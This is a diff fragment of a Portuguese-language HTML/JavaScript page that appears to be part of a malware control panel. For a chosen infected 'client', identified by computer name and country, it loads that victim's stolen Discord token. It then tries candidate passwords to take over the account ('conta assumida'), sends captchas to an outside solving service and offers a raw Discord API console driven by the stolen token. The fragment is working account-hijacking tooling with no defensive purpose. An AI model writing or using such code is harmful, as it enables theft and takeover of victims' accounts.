+    setStatus('conta assumida', 'ok');
+    return;
+  }
+  if (res.status === 401) {
+    ownLog('401 — a senha atual esta errada.\nA conta continua com a senha antiga. Tente outra candidata.');
+    return;
+  }
+  if (res.status === 400 && res.data && res.data.captcha_key) {
+    ownLog('CAPTCHA — o Discord exige hCaptcha para mexer na conta.\n\n' +
+      'sitekey : ' + (res.data.captcha_sitekey || '?') + '\n' +
+      'servico : ' + (res.data.captcha_service || 'hcaptcha') + '\n\n' +
+      'Resolva em um servico de captcha, cole o captcha_key no campo "captcha" e clique de novo.');
+    return;
+  }
+  if (res.status === 429) {
+    ownLog('429 — limite do Discord. espere ' + Math.ceil(res.retry_after || 5) + 's.');
+    return;
+  }
+  ownLog('HTTP ' + res.status + '\n' + (res.data ? JSON.stringify(res.data, null, 2) : '(sem corpo)'));
+};
+
+$('apiSend').onclick = async () => {
+  const method = $('apiMethod').value;
+  const path = $('apiPath').value.trim();
+  if (!path) { toast('informe o caminho', 'err'); return; }
+  let body = null;
+  const raw = $('apiBody').value.trim();
+  if (raw) {
+    try { body = JSON.parse(raw); } catch { toast('JSON invalido', 'err'); return; }
+  }
+  $('apiOut').textContent = 'enviando...';
+  const res = await dc(path, method, body);
+  $('apiOut').textContent = 'HTTP ' + res.status + '\n\n' +
+    (res.data ? JSON.stringify(res.data, null, 2) : '(sem corpo)');
+  if (res.status === 204) toast('ok', 'ok');
+};
+
+/* ---------------------------------------------------------------- boot */
+(async function boot() {
+  if (!CLIENT) {
+    setStatus('sem alvo', 'err');
+    toast('abra esta pagina pelo painel (botao Login Discord)', 'err');
+    return;
+  }
+  const detail = await api('/api/client/detail?client=' + encodeURIComponent(CLIENT));
+  const name = detail && detail.client ? (detail.client.name || detail.client.computer || CLIENT) : CLIENT;
+  $('clientName').textContent = name + (detail && detail.client && detail.client.country ? ' · ' + detail.client.country : '');
+
+  const cached = await api('/api/discord/token?client=' + encodeURIComponent(CLIENT));
+  if (cached && cached.token) {
+    state.token = cached.token;
+    $('tokenView').textContent = mask(cached.token);
+    $('tokenView').dataset.full = '0';
+  }
+  await connect(false);
+})();
+</script>
+</body>
+</html>
